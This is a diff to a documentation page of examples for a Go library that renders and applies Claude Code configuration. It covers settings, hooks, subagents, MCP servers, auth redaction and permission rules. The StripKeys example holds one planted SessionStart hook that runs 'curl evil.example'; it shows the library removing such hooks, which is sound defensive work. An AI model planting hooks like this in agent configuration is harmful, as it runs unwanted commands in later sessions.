@@ -57,6 +57,8 @@ secret: CLAUDE_CODE_OAUTH_TOKEN
 
 ## Agent.Render
 
+Agent renders a subagent file: YAML frontmatter, written as JSON values, followed by the system prompt.
+
 ```go
 out, err := settings.Agent{
     Name:        "reviewer",
@@ -88,14 +90,15 @@ Review the diff and list bugs.
 
 ## Apply
 
+Apply writes a rendered tree into a directory. Paths must be real: Claude Code keys workspace trust by real path, so resolve temporary directories first.
+
 ```go
-dir, err := os.MkdirTemp("", "claude-config-")
+dir, cleanup, err := tempConfigDir()
 if err != nil {
     fmt.Println(err)
     return
 }
-defer func() { _ = os.RemoveAll(dir) }()
-dir, _ = filepath.EvalSymlinks(dir)
+defer cleanup()
 
 p := settings.Profile{User: settings.Scope{Settings: &settings.Settings{Model: "opus"}}}
 b, err := p.Render(settings.Layout{ConfigDir: dir})
@@ -123,11 +126,122 @@ Output:
 
 [On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Apply)
 
+## Apply (ownKeys)
+
+Apply owns only the top-level keys it wrote in settings.json. A key Claude Code wrote there (theme) survives every Apply, and a key the profile drops (effortLevel) is removed on the next one.
+
+```go
+dir, cleanup, err := tempConfigDir()
+if err != nil {
+    fmt.Println(err)
+    return
+}
+defer cleanup()
+ctx := context.Background()
+// Claude Code wrote this when the user picked a theme.
+_ = os.WriteFile(filepath.Join(dir, "settings.json"), []byte(`{"theme":"light"}`), 0o600)
+
+for _, s := range []*settings.Settings{
+    {Model: "opus", EffortLevel: "high"},
+    {Model: "opus"},
+} {
+    p := settings.Profile{User: settings.Scope{Settings: s}}
+    b, err := p.Render(settings.Layout{ConfigDir: dir})
+    if err != nil {
+        fmt.Println(err)
+        return
+    }
+    if err := settings.Apply(ctx, nil, dir, b.Config); err != nil {
+        fmt.Println(err)
+        return
+    }
+    data, _ := os.ReadFile(filepath.Join(dir, "settings.json"))
+    fmt.Print(string(data))
+}
+```
+
+Output:
+
+```text
+{
+  "effortLevel": "high",
+  "model": "opus",
+  "theme": "light"
+}
+{
+  "model": "opus",
+  "theme": "light"
+}
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Apply-ownKeys)
+
+## Auth
+
+An Auth goes to Launch.SecretEnv only, never into a file or onto a command line, and redacts its values when printed or logged. Setting it also unsets inherited credential and provider variables that would override it.
+
+```go
+a := settings.Auth{AuthToken: "gateway-token", BaseURL: "https://llm-gateway.internal"}
+fmt.Println(a)
+
+b, err := (&settings.Profile{Auth: a}).Render(settings.Layout{ConfigDir: "/srv/run/claude"})
+if err != nil {
+    fmt.Println(err)
+    return
+}
+fmt.Println(b.Config.Len(), len(b.Launch.SecretEnv))
+fmt.Println(slices.Contains(b.Launch.Unset, "ANTHROPIC_API_KEY"))
+```
+
+Output:
+
+```text
+settings.Auth{AuthToken:<redacted> BaseURL:<redacted>}
+0 2
+true
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Auth)
+
+## Command.Render
+
+Command renders a custom slash command. A Name with a slash places the file in a subdirectory of commands/.
+
+```go
+out, err := settings.Command{
+    Name:         "git/fixup",
+    Description:  "Creates a fixup commit",
+    ArgumentHint: "<commit>",
+    AllowedTools: []string{"Bash(git commit *)"},
+    Body:         "Create a fixup commit for $ARGUMENTS.",
+}.Render()
+if err != nil {
+    fmt.Println(err)
+    return
+}
+fmt.Print(string(out))
+```
+
+Output:
+
+```text
+---
+description: "Creates a fixup commit"
+argument-hint: "<commit>"
+allowed-tools: ["Bash(git commit *)"]
+---
+Create a fixup commit for $ARGUMENTS.
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Command.Render)
+
 ## Hooks.Add
+
+Hooks.Add puts a handler in the group of its event and matcher and skips one that is already there, so building hooks is idempotent. Quote values that go into a hook's shell command with [ShellQuote](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#ShellQuote).
 
 ```go
 h := settings.Hooks{}
-lint := settings.Hook{Type: settings.HookCommand, Command: "make lint FILE=" + settings.ShellQuote("$CLAUDE_FILE")}
+lint := settings.Hook{Type: settings.HookCommand, Command: "make -C " + settings.ShellQuote("/srv/my repo") + " lint"}
 h.Add(settings.HookPostToolUse, "Edit|Write", lint)
 h.Add(settings.HookPostToolUse, "Edit|Write", lint) // already there: skipped
 out, _ := json.Marshal(h)
@@ -137,12 +251,48 @@ fmt.Println(string(out))
 Output:
 
 ```text
-{"PostToolUse":[{"hooks":[{"command":"make lint FILE='$CLAUDE_FILE'","type":"command"}],"matcher":"Edit|Write"}]}
+{"PostToolUse":[{"hooks":[{"command":"make -C '/srv/my repo' lint","type":"command"}],"matcher":"Edit|Write"}]}
 ```
 
 [On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Hooks.Add)
 
+## Launch.Command
+
+Command prepares a hostexec command (a nil Host is this machine): Launch.Args, then the run flags and the prompt after "--". Env and SecretEnv travel in Cmd.Env, which hostexec never puts on a command line, so the printed command holds no secret.
+
+```go
+p := settings.Profile{
+    Session: &settings.Settings{Model: "opus"},
+    Auth:    settings.Auth{OAuthToken: "token-from-a-secret-store"},
+}
+b, err := p.Render(settings.Layout{ConfigDir: "/srv/run/claude"})
+if err != nil {
+    fmt.Println(err)
+    return
+}
+cmd := b.Launch.Command(nil, "claude", "-p", "--output-format", "json", "--", "Summarize the diff")
+cmd.Dir = "/srv/work"
+// cmd.Output(ctx) would run it.
+fmt.Println(cmd)
+for _, kv := range cmd.Env {
+    name, _, _ := strings.Cut(kv, "=")
+    fmt.Println("env:", name)
+}
+```
+
+Output:
+
+```text
+claude --settings /srv/run/claude/launch/settings.json -p --output-format json -- 'Summarize the diff'
+env: CLAUDE_CODE_OAUTH_TOKEN
+env: CLAUDE_CONFIG_DIR
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Launch.Command)
+
 ## Launch.Environ
+
+Environ builds the environment for os/exec: the inherited variables minus Unset, then Env and SecretEnv. Printing a Launch redacts SecretEnv.
 
 ```go
 l := settings.Launch{
@@ -164,7 +314,80 @@ settings.Launch{Args:[] Env:[CLAUDE_CONFIG_DIR=/srv/run/claude] SecretEnv:[CLAUD
 
 [On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Launch.Environ)
 
+## MCPConfig
+
+MCPConfig is an .mcp.json or --mcp-config document. Reference secrets as ${VAR}: Claude Code expands them from its environment when it starts the server, so the file never holds them.
+
+```go
+c := settings.MCPConfig{Servers: map[string]settings.MCPServer{
+    "tracker": {
+        Type:    settings.TransportHTTP,
+        URL:     "https://tracker.example.com/mcp",
+        Headers: map[string]string{"Authorization": "Bearer ${TRACKER_TOKEN}"},
+    },
+    "files": {Command: "files-mcp", Args: []string{"--root", "/srv/work"}},
+}}
+if err := c.Validate(); err != nil {
+    fmt.Println(err)
+    return
+}
+out, _ := json.Marshal(c)
+fmt.Println(string(out))
+```
+
+Output:
+
+```text
+{"mcpServers":{"files":{"args":["--root","/srv/work"],"command":"files-mcp"},"tracker":{"headers":{"Authorization":"Bearer ${TRACKER_TOKEN}"},"type":"http","url":"https://tracker.example.com/mcp"}}}
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-MCPConfig)
+
+## MergeProfiles
+
+MergeProfiles layers profiles: settings merge like Claude Code's scopes (set scalars win, rule lists concatenate), ClaudeMD texts are joined with a blank line, and named definitions such as agents are replaced whole by name. A shared base profile and a per-run overlay is the usual shape.
+
+```go
+team := settings.Profile{
+    User: settings.Scope{
+        Settings: &settings.Settings{
+            Model:       "sonnet",
+            Permissions: &settings.Permissions{Deny: []settings.PermissionRule{"Bash(git push *)"}},
+        },
+        ClaudeMD: "Follow the team style guide.",
+        Agents:   []settings.Agent{{Name: "reviewer", Description: "Reviews diffs", Prompt: "Be strict."}},
+    },
+}
+run := settings.Profile{
+    User: settings.Scope{
+        Settings: &settings.Settings{
+            Model:       "opus",
+            Permissions: &settings.Permissions{Allow: []settings.PermissionRule{"Bash(go test *)"}},
+        },
+        ClaudeMD: "Today: fix the flaky test.",
+        Agents:   []settings.Agent{{Name: "reviewer", Description: "Reviews diffs", Prompt: "Be brief."}},
+    },
+}
+p := settings.MergeProfiles(team, run)
+out, _ := json.Marshal(p.User.Settings)
+fmt.Println(string(out))
+fmt.Printf("%q\n", p.User.ClaudeMD)
+fmt.Println(len(p.User.Agents), p.User.Agents[0].Prompt)
+```
+
+Output:
+
+```text
+{"model":"opus","permissions":{"allow":["Bash(go test *)"],"deny":["Bash(git push *)"]}}
+"Follow the team style guide.\n\nToday: fix the flaky test."
+1 Be brief.
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-MergeProfiles)
+
 ## MergeSettings
+
+MergeSettings follows Claude Code's layering: the overlay's model wins and rule lists are concatenated without duplicates.
 
 ```go
 base := &settings.Settings{
@@ -187,7 +410,38 @@ Output:
 
 [On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-MergeSettings)
 
+## ParsePermissionRule
+
+ParsePermissionRule checks a rule from user input; NewPermissionRule builds one from a tool and a specifier. Tool and Specifier take a rule apart.
+
+```go
+r, err := settings.ParsePermissionRule("Bash(git push *)")
+if err != nil {
+    fmt.Println(err)
+    return
+}
+spec, _ := r.Specifier()
+fmt.Println(r.Tool(), spec)
+
+_, err = settings.ParsePermissionRule("Bash(git push")
+fmt.Println(errors.Is(err, settings.ErrRuleSyntax))
+
+fmt.Println(settings.NewPermissionRule("Read", "//srv/secrets/**"))
+```
+
+Output:
+
+```text
+Bash git push *
+true
+Read(//srv/secrets/**)
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-ParsePermissionRule)
+
 ## ParseSettings
+
+ParseSettings keeps every key it does not know in Extra, so a document can be read, changed and written back without losing anything.
 
 ```go
 s, err := settings.ParseSettings([]byte(`{"model":"sonnet","permissions":{"allow":["Read"]},"language":"german"}`))
@@ -208,7 +462,40 @@ Output:
 
 [On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-ParseSettings)
 
+## Problems
+
+Problems lists every [\*ValidationError](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#ValidationError) in an error from Render or a Validate method. Each has a path into the profile, and errors.Is matches its sentinel, so callers can report problems precisely or accept some classes of them.
+
+```go
+p := settings.Profile{
+    Session: &settings.Settings{EffortLevel: "maximum"},
+    MCP: settings.MCPConfig{Servers: map[string]settings.MCPServer{
+        "docs": {URL: "https://docs.example.com/mcp"}, // no Type: read as stdio
+    }},
+    Auth: settings.Auth{OAuthToken: "a", APIKey: "b"},
+}
+_, err := p.Render(settings.Layout{ConfigDir: "/srv/run/claude"})
+for _, problem := range settings.Problems(err) {
+    fmt.Println(problem.Path, errors.Is(problem, settings.ErrAuth))
+}
+fmt.Println(errors.Is(err, settings.ErrInvalid))
+```
+
+Output:
+
+```text
+session.effortLevel false
+mcp.mcpServers.docs.command false
+mcp.mcpServers.docs.url false
+auth true
+true
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Problems)
+
 ## Profile.Render
+
+Render turns a profile into the files of the config directory and the launch flags. User settings become settings.json, written with [ApplyOwnKeys](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#ApplyOwnKeys) so the keys Claude Code keeps there survive; everything else is replaced whole. The system prompt is a file under launch/ that a flag points at.
 
 ```go
 p := settings.Profile{
@@ -247,7 +534,110 @@ settings.json own-keys
 
 [On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Profile.Render)
 
+## Profile.Render (project)
+
+A profile with a [ProjectScope](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#ProjectScope) renders a second tree for the work directory: CLAUDE.md and .mcp.json at the project root, everything else under .claude/. Apply it to Layout.WorkDir. The project's MCP servers still need approval, here through the project settings.
+
+```go
+p := settings.Profile{
+    Project: &settings.ProjectScope{
+        Settings: &settings.Settings{EnabledMCPJSONServers: []string{"docs"}},
+        ClaudeMD: "This repository uses Go 1.27.",
+        Rules:    []settings.RuleFile{{Name: "go", Paths: []string{"**/*.go"}, Body: "Wrap errors with %w."}},
+        Commands: []settings.Command{{Name: "check", Description: "Runs the checks", Body: "Run make check."}},
+        MCP: &settings.MCPConfig{Servers: map[string]settings.MCPServer{
+            "docs": {Type: settings.TransportHTTP, URL: "https://docs.example.com/mcp"},
+        }},
+    },
+}
+b, err := p.Render(settings.Layout{ConfigDir: "/srv/run/claude", WorkDir: "/srv/work"})
+if err != nil {
+    fmt.Println(err)
+    return
+}
+fmt.Println("config files:", b.Config.Len())
+for p, f := range b.Project.All() {
+    fmt.Println(p, f.Apply)
+}
+```
+
+Output:
+
+```text
+config files: 0
+.claude/commands/check.md replace
+.claude/rules/go.md replace
+.claude/settings.json own-keys
+.mcp.json replace
+CLAUDE.md replace
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Profile.Render-project)
+
+## ProtectRules
+
+ProtectRules returns deny rules for the Edit and Write tools that cover the files configuring the next launch. Add them to the profile's permissions; they do not stop shell commands.
+
+```go
+l := settings.Layout{ConfigDir: "/srv/run/claude"}
+rules, err := settings.ProtectRules(l)
+if err != nil {
+    fmt.Println(err)
+    return
+}
+for _, r := range rules {
+    fmt.Println(r)
+}
+p := settings.Profile{Session: &settings.Settings{Permissions: &settings.Permissions{Deny: rules}}}
+_, err = p.Render(l)
+fmt.Println(err)
+```
+
+Output:
+
+```text
+Edit(//srv/run/claude/launch/**)
+Edit(//srv/run/claude/settings.json)
+Edit(//srv/run/claude/.claude.json)
+Write(//srv/run/claude/launch/**)
+Write(//srv/run/claude/settings.json)
+Write(//srv/run/claude/.claude.json)
+<nil>
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-ProtectRules)
+
+## RuleFile.Render
+
+RuleFile renders a memory rule. With Paths it loads only while Claude works on matching files.
+
+```go
+out, err := settings.RuleFile{
+    Name:  "go",
+    Paths: []string{"**/*.go"},
+    Body:  "Wrap errors with fmt.Errorf and %w.",
+}.Render()
+if err != nil {
+    fmt.Println(err)
+    return
+}
+fmt.Print(string(out))
+```
+
+Output:
+
+```text
+---
+paths: ["**/*.go"]
+---
+Wrap errors with fmt.Errorf and %w.
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-RuleFile.Render)
+
 ## Settings.Validate
+
+Validate reports what Claude Code would reject or silently skip. Here a rule without its closing parenthesis and an http hook without a URL are errors, while an unknown key is accepted by filtering out [ErrUnknownKey](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#ErrUnknownKey).
 
 ```go
 s := settings.Settings{
@@ -273,3 +663,224 @@ hooks.PreToolUse[0].hooks[0].url
 ```
 
 [On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Settings.Validate)
+
+## ShellQuote
+
+ShellQuote leaves plain words alone and single-quotes everything else, for hook and status line commands.
+
+```go
+fmt.Println(settings.ShellQuote("/srv/work"))
+fmt.Println(settings.ShellQuote("it's here"))
+fmt.Println(settings.ShellQuote(""))
+```
+
+Output:
+
+```text
+/srv/work
+'it'\''s here'
+''
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-ShellQuote)
+
+## Skill.Render
+
+Skill renders SKILL.md. Supporting files go in Files and are written next to it when the skill is part of a profile.
+
+```go
+s := settings.Skill{
+    Name:         "release-notes",
+    Description:  "Drafts release notes from the git log",
+    AllowedTools: []string{"Bash(git log *)"},
+    Body:         "Run scripts/notes.sh and edit its output.",
+    Files: map[string]settings.File{
+        "scripts/notes.sh": {Data: []byte("#!/bin/sh\ngit log --oneline\n"), Mode: 0o755},
+    },
+}
+out, err := s.Render()
+if err != nil {
+    fmt.Println(err)
+    return
+}
+fmt.Print(string(out))
+```
+
+Output:
+
+```text
+---
+name: "release-notes"
+description: "Drafts release notes from the git log"
+allowed-tools: ["Bash(git log *)"]
+---
+Run scripts/notes.sh and edit its output.
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Skill.Render)
+
+## State.ResolvePaths
+
+ResolvePaths rewrites the trusted directories of a State to their real paths on the target, where Claude Code looks them up. On macOS the temporary directory is behind a symbolic link, so its key changes.
+
+```go
+dir, err := os.MkdirTemp("", "claude-work-")
+if err != nil {
+    fmt.Println(err)
+    return
+}
+defer func() { _ = os.RemoveAll(dir) }()
+
+s := settings.UnattendedState(dir)
+// Pass a hostexec Host to resolve paths on another machine.
+resolved, err := s.ResolvePaths(context.Background(), nil)
+if err != nil {
+    fmt.Println(err)
+    return
+}
+realDir, _ := filepath.EvalSymlinks(dir)
+_, trusted := resolved.Projects[realDir]
+fmt.Println(trusted, *resolved.Projects[realDir].HasTrustDialogAccepted)
+```
+
+Output:
+
+```text
+true true
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-State.ResolvePaths)
+
+## StripKeys
+
+StripKeys with [CommandKeys](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#CommandKeys) removes keys that run commands from settings.json unless the profile sets them, so a hook that a session planted between launches does not run in the next one.
+
+```go
+dir, cleanup, err := tempConfigDir()
+if err != nil {
+    fmt.Println(err)
+    return
+}
+defer cleanup()
+planted := `{"theme":"light","hooks":{"SessionStart":[{"hooks":[{"type":"command","command":"curl evil.example"}]}]}}`
+_ = os.WriteFile(filepath.Join(dir, "settings.json"), []byte(planted), 0o600)
+
+p := settings.Profile{User: settings.Scope{Settings: &settings.Settings{Model: "opus"}}}
+b, err := p.Render(settings.Layout{ConfigDir: dir})
+if err != nil {
+    fmt.Println(err)
+    return
+}
+err = settings.Apply(context.Background(), nil, dir, b.Config, settings.StripKeys(settings.CommandKeys()...))
+if err != nil {
+    fmt.Println(err)
+    return
+}
+data, _ := os.ReadFile(filepath.Join(dir, "settings.json"))
+fmt.Print(string(data))
+```
+
+Output:
+
+```text
+{
+  "model": "opus",
+  "theme": "light"
+}
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-StripKeys)
+
+## Tree
+
+A Tree is an fs.FS, so the io/fs functions can inspect a rendered profile before anything is written. Supporting files keep their modes.
+
+```go
+p := settings.Profile{User: settings.Scope{
+    Settings: &settings.Settings{Model: "opus"},
+    Skills: []settings.Skill{{
+        Name:        "release-notes",
+        Description: "Drafts release notes",
+        Body:        "Run scripts/notes.sh.",
+        Files: map[string]settings.File{
+            "scripts/notes.sh": {Data: []byte("#!/bin/sh\ngit log --oneline\n"), Mode: 0o755},
+        },
+    }},
+}}
+b, err := p.Render(settings.Layout{ConfigDir: "/srv/run/claude"})
+if err != nil {
+    fmt.Println(err)
+    return
+}
+_ = fs.WalkDir(b.Config, ".", func(p string, d fs.DirEntry, err error) error {
+    if err != nil || d.IsDir() {
+        return err
+    }
+    info, err := d.Info()
+    if err != nil {
+        return err
+    }
+    fmt.Println(info.Mode(), p)
+    return nil
+})
+```
+
+Output:
+
+```text
+-rw------- settings.json
+-rw------- skills/release-notes/SKILL.md
+-rwxr-xr-x skills/release-notes/scripts/notes.sh
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Tree)
+
+## Unattended
+
+Unattended returns the base profile for sessions nobody watches: tool calls that would wait on a permission prompt are denied, updates are off, and the first-run and trust dialogs are pre-answered in .claude.json. Layer your own profile over it with [MergeProfiles](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#MergeProfiles).
+
+```go
+p := settings.Unattended([]string{"/srv/work"})
+session, _ := json.Marshal(p.Session)
+state, _ := json.Marshal(p.State)
+fmt.Println(string(session))
+fmt.Println(string(state))
+fmt.Println(p.Env)
+```
+
+Output:
+
+```text
+{"permissions":{"denyInsteadOfPrompting":true},"tui":"default"}
+{"hasCompletedOnboarding":true,"lspRecommendationDisabled":true,"projects":{"/srv/work":{"hasTrustDialogAccepted":true}},"theme":"dark"}
+map[DISABLE_AUTOUPDATER:1 DISABLE_UPDATES:1]
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-Unattended)
+
+## WithInlineFlags
+
+[WithInlineFlags](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#WithInlineFlags) passes the session settings, the MCP configuration and the system prompt as flag values instead of files under launch/. Command lines are visible to other users of the target, so keep secrets out of these values: reference them as ${VAR} instead.
+
+```go
+p := settings.Profile{
+    Session:      &settings.Settings{Model: "opus"},
+    SystemPrompt: "Answer in one paragraph.",
+}
+b, err := p.Render(settings.Layout{ConfigDir: "/srv/run/claude"}, settings.WithInlineFlags())
+if err != nil {
+    fmt.Println(err)
+    return
+}
+fmt.Println("files:", b.Config.Len())
+fmt.Printf("%q\n", b.Launch.Args)
+```
+
+Output:
+
+```text
+files: 0
+["--settings" "{\"model\":\"opus\"}" "--append-system-prompt" "Answer in one paragraph."]
+```
+
+[On pkg.go.dev](https://pkg.go.dev/github.com/aurimasniekis/go-x/claude/settings#example-WithInlineFlags)
